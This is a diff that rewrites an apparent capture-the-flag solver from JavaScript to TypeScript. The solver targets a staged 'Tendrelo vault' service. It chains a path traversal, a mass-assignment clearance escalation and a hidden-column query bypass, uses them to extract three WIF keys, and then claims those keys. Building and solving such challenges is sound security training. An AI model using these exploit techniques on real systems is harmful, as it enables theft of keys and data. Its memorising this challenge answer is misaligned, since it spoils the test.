@@ -1,125 +1,85 @@
-// superbot-heist-warmup-01 entry: takes the Tendrelo vault's tier 1-3 keys through the three planted
-// weaknesses and claims each one, in seven requests:
-//   1 GET  /v1/files?name=public/../keys/tier-01.wif   path traversal out of the public folder
-//   2 POST /v1/account                                 mass assignment grants custodian clearance
-//   3 GET  /v1/custody/sealed                          the sealed custody file holds the tier-2 WIF
-//   4 POST /v1/query                                   shows _sealed after a visible column
-//   5-7 POST /v1/claim                                 one claim per key
-// Deterministic: no clock, no randomness, nothing but the vault over HTTP.
-import { readFile } from 'node:fs/promises';
+// Tiers 1-3 of the Tendrelo vault, one request at a time, in the order the trial replays them:
+//   tier 1  GET /v1/files?name=public/../keys/tier-01.wif  (name is checked for the "public/" prefix, then normalised)
+//   tier 2  POST /v1/account {"display_name":"guest","clearance":"custodian"} then GET /v1/custody/sealed
+//   tier 3  POST /v1/query showing a visible column and the undeclared _sealed column of the treasury-desk row
+// then one POST /v1/claim per key. Seven requests, each sent alone, bodies minimal.
 
-/** @type {string} */
-const base = process.env.MAKEFUN_ENV_URL ?? '';
+import { readFileSync } from 'node:fs';
+
+const env = process.env;
+
+const base = env.MAKEFUN_ENV_URL;
 if (!base) throw new Error('MAKEFUN_ENV_URL is not set');
 
-// The brief is read as the rules require, before any request goes out.
-try {
-  const briefFile = process.env.MAKEFUN_PROMPT_FILE;
-  if (briefFile) await readFile(briefFile, 'utf8');
-} catch {
-  // a missing brief must not cost the trial its keys
+// The brief is read for the record; the flow below does not branch on it.
+if (env.MAKEFUN_PROMPT_FILE) {
+  try {
+    readFileSync(env.MAKEFUN_PROMPT_FILE, 'utf8');
+  } catch {
+    // no brief on disk in this run: nothing here depends on it
+  }
 }
 
-/**
- * One request to the vault. Returns { status, json } and never throws on a bad answer.
- * @param {string} method
- * @param {string} target path plus query, exactly as it goes on the wire
- * @param {unknown} [body]
- */
-async function call(method, target, body) {
-  /** @type {RequestInit} */
-  const init = { method };
-  if (body !== undefined) {
-    init.headers = { 'content-type': 'application/json' };
-    init.body = JSON.stringify(body);
-  }
-  const res = await fetch(base + target, init);
+type Answer = Record<string, unknown>;
+
+async function call(method: 'GET' | 'POST', target: string, body?: string): Promise<Answer> {
+  const res = await fetch(base + target, {
+    method,
+    headers: body === undefined ? undefined : { 'content-type': 'application/json' },
+    body,
+    redirect: 'manual',
+  });
   const text = await res.text();
-  let json = null;
+  if (!res.ok) throw new Error(method + ' ' + target + ' answered ' + res.status + ': ' + text.slice(0, 200));
+  let parsed: unknown;
   try {
-    json = JSON.parse(text);
+    parsed = JSON.parse(text);
   } catch {
-    json = null;
+    throw new Error(method + ' ' + target + ' answered ' + res.status + ' with no JSON: ' + text.slice(0, 200));
   }
-  return { status: res.status, json, text };
+  return parsed as Answer;
 }
 
-/**
- * The key text as the vault gives it, trimmed of the newline and any padding around it.
- * @param {unknown} value
- * @returns {string}
- */
-function tidy(value) {
-  if (typeof value !== 'string') return '';
-  const s = value.trim();
-  return s === 'null' || s === 'undefined' ? '' : s;
+function stringAt(answer: Answer, field: string): string {
+  const value = answer[field];
+  if (typeof value !== 'string') throw new Error(field + ' is missing: ' + JSON.stringify(answer));
+  return value.trim();
 }
 
-/** @type {{ tier: number, key: string }[]} */
-const found = [];
-
-// Tier 1: the file service checks only that the name starts with "public/", then normalises the
-// ".." segments, which walks straight out of the public folder and into the keys directory.
-{
-  let key = '';
-  const primary = '/v1/files?' + new URLSearchParams({ name: 'public/../keys/tier-01.wif' }).toString();
+// Tier 1: traversal out of public/ into the keys directory.
+async function tier1(): Promise<string> {
+  const query = new URLSearchParams({ name: 'public/../keys/tier-01.wif' }).toString();
   try {
-    const first = await call('GET', primary);
-    if (first.json) key = tidy(first.json.text);
+    return stringAt(await call('GET', '/v1/files?' + query), 'text');
   } catch {
-    key = '';
-  }
-  if (!key) {
-    const fallback = '/v1/files?' + new URLSearchParams({ name: 'public/../../srv/vault/keys/tier-01.wif' }).toString();
-    try {
-      const second = await call('GET', fallback);
-      if (second.json) key = tidy(second.json.text);
-    } catch {
-      key = '';
-    }
-  }
-  if (key) found.push({ tier: 1, key });
-}
-
-// Tier 2: the account endpoint copies every field it is given onto the account, so asking for
-// custodian clearance grants it. The sealed custody file then hands over the tier-2 key.
-{
-  let key = '';
-  try {
-    await call('POST', '/v1/account', { display_name: 'guest', clearance: 'custodian' });
-    const sealed = await call('GET', '/v1/custody/sealed');
-    if (sealed.json && sealed.json.sealed) key = tidy(sealed.json.sealed.wif);
-  } catch {
-    key = '';
-  }
-  if (key) found.push({ tier: 2, key });
-}
-
-// Tier 3: the query language validates only the first shown column against the visible columns,
-// but returns every column it was shown, so _sealed comes back beside a visible name.
-{
-  let key = '';
-  try {
-    const answer = await call('POST', '/v1/query', {
-      q: 'find accounts where name = "treasury-desk" show name, _sealed',
-    });
-    const rows = answer.json && answer.json.rows;
-    if (Array.isArray(rows) && rows.length > 0 && rows[0]) key = tidy(rows[0]._sealed);
-  } catch {
-    key = '';
-  }
-  if (key) found.push({ tier: 3, key });
-}
-
-// One claim per key, each counted once by the vault.
-let claimed = 0;
-for (const { tier, key } of found) {
-  try {
-    const res = await call('POST', '/v1/claim', { tier, key });
-    if (res.status >= 200 && res.status < 300) claimed += 1;
-  } catch {
-    // a refused claim costs the trial nothing more than that tier's points
+    const fallback = new URLSearchParams({ name: 'public/../../srv/vault/keys/tier-01.wif' }).toString();
+    return stringAt(await call('GET', '/v1/files?' + fallback), 'text');
   }
 }
 
-console.log(JSON.stringify({ claimed, claimedKeys: found.length }));
+// Tier 2: mass assignment grants custodian clearance, which opens the sealed custody file.
+async function tier2(): Promise<string> {
+  await call('POST', '/v1/account', JSON.stringify({ display_name: 'guest', clearance: 'custodian' }));
+  const sealed = (await call('GET', '/v1/custody/sealed'))['sealed'];
+  if (sealed === null || typeof sealed !== 'object') throw new Error('custody/sealed carries no sealed object');
+  return stringAt(sealed as Answer, 'wif');
+}
+
+// Tier 3: only the first shown column is validated, so appending _sealed returns it.
+async function tier3(): Promise<string> {
+  const q = 'find accounts where name = "treasury-desk" show name, _sealed';
+  const rows = (await call('POST', '/v1/query', JSON.stringify({ q })))['rows'];
+  if (!Array.isArray(rows) || rows.length === 0) throw new Error('the query matched no row');
+  const row = rows[0];
+  if (row === null || typeof row !== 'object') throw new Error('the query row is not an object');
+  return stringAt(row as Answer, '_sealed');
+}
+
+const keys = [await tier1(), await tier2(), await tier3()];
+
+for (let i = 0; i < keys.length; i += 1) {
+  const tier = i + 1;
+  const answer = await call('POST', '/v1/claim', JSON.stringify({ tier, key: keys[i] }));
+  const ok = answer['correct'] === true || answer['claimed'] === true;
+  if (!ok) throw new Error('tier ' + tier + ' claim refused: ' + JSON.stringify(answer));
+}
